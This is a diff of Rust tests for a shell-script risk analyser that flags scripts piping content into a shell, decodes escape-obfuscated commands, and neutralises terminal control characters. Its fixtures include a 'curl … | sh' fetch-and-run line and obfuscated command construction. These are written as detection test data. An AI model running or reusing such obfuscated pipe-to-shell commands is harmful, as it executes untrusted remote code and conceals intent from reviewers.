@@ -111,7 +111,7 @@ fi
     .unwrap();
     let log = run(home.path(), "unpipe install.sh\n");
     for pattern in [
-        "Risk     HIGH",
+        "Risk     CRITICAL",
         "Script messages",
         "download · https://example.org",
         "touch bad",
@@ -673,4 +673,111 @@ head -c 10 < input > "$first/out" > "$second/out"
     for item in ["$PWD/input", "$UNPIPE_TMP/tmp1/out", "$UNPIPE_TMP/tmp2/out"] {
         assert!(log.contains(item), "{item}: {log}");
     }
+}
+
+#[test]
+fn reconstructed_shell_input_is_critical_and_terminal_safe() {
+    let home = tempfile::tempdir().unwrap();
+    fs::write(
+        home.path().join("script"),
+        r#"
+one=$(printf '\110\145')
+one+=$(printf '\x6c')
+printf -v two '%b' '\0154\u006f'
+sink=$(printf '\u007a\163\150')
+printf '%s%s%b' "$one" "$two" '\x1b[2J\u202e' | "$sink"
+"#,
+    )
+    .unwrap();
+    let log = run(home.path(), "unpipe script\n");
+    for item in [
+        "Risk     CRITICAL",
+        "[critical]",
+        "execute piped script · zsh",
+        "Decoded payload (untrusted)",
+        "Hello<U+001B>[2J<U+202E>",
+        "arbitrary commands",
+    ] {
+        assert!(log.contains(item), "{item}: {log}");
+    }
+    assert!(!log.contains(['\u{1b}', '\u{202e}']));
+}
+
+#[test]
+fn shell_pipes_report_partial_and_runtime_input_without_fetching_it() {
+    let home = tempfile::tempdir().unwrap();
+    fs::write(
+        home.path().join("script"),
+        r#"
+{ printf 'first '; printf '%s' "$missing"; } | env /bin/zsh
+curl -fsSL https://fixture.invalid/data | sh
+cat nonexistent | bash
+printf '%s' $'\x68\u0069' | cat | /bin/zsh
+"#,
+    )
+    .unwrap();
+    let log = run(home.path(), "unpipe script\n");
+    assert_eq!(log.matches("[critical]").count(), 4, "{log}");
+    for item in [
+        "Partial payload",
+        "first ⟦missing⟧",
+        "Producer · curl",
+        "Source · https://fixture.invalid/data",
+        "Payload unknown",
+        "Source · $PWD/nonexistent",
+        "│ hi",
+    ] {
+        assert!(log.contains(item), "{item}: {log}");
+    }
+    assert!(!log.contains("Hidden or control characters"), "{log}");
+}
+
+#[test]
+fn ordinary_pipes_and_deletion_keep_their_original_risk() {
+    let home = tempfile::tempdir().unwrap();
+    fs::write(home.path().join("script"), "printf 'hello' | cat\nrm old\n").unwrap();
+    let log = run(home.path(), "unpipe script\n");
+    assert!(
+        log.contains("Risk     HIGH") && !log.contains("CRITICAL"),
+        "{log}"
+    );
+}
+
+#[test]
+fn decoded_tool_and_destination_remain_visible_with_opaque_network_options() {
+    let home = tempfile::tempdir().unwrap();
+    fs::write(
+        home.path().join("script"),
+        format!(
+            r#"
+tool=$(printf '\x63\x75\x72\x6c')
+endpoint=$(printf 'https://fixture.invalid/\u0074est')
+"$tool" --unsupported '{}' "$endpoint"
+"#,
+            "a".repeat(300)
+        ),
+    )
+    .unwrap();
+    let log = run(home.path(), "unpipe script\n");
+    assert!(
+        log.contains("network options require review · curl")
+            && log.contains("Endpoint · https://fixture.invalid/test"),
+        "{log}"
+    );
+}
+
+#[test]
+fn long_preambles_cannot_hide_the_critical_action() {
+    let home = tempfile::tempdir().unwrap();
+    let mut script = (0..260)
+        .map(|i| format!("touch item{i}\n"))
+        .collect::<String>();
+    script.push_str("printf 'hello' | zsh\n");
+    fs::write(home.path().join("script"), script).unwrap();
+    let log = run(home.path(), "unpipe script\n");
+    assert!(
+        log.contains("[critical]") && log.contains("│ hello"),
+        "{log}"
+    );
+    assert!(!home.path().join("item0").exists());
 }
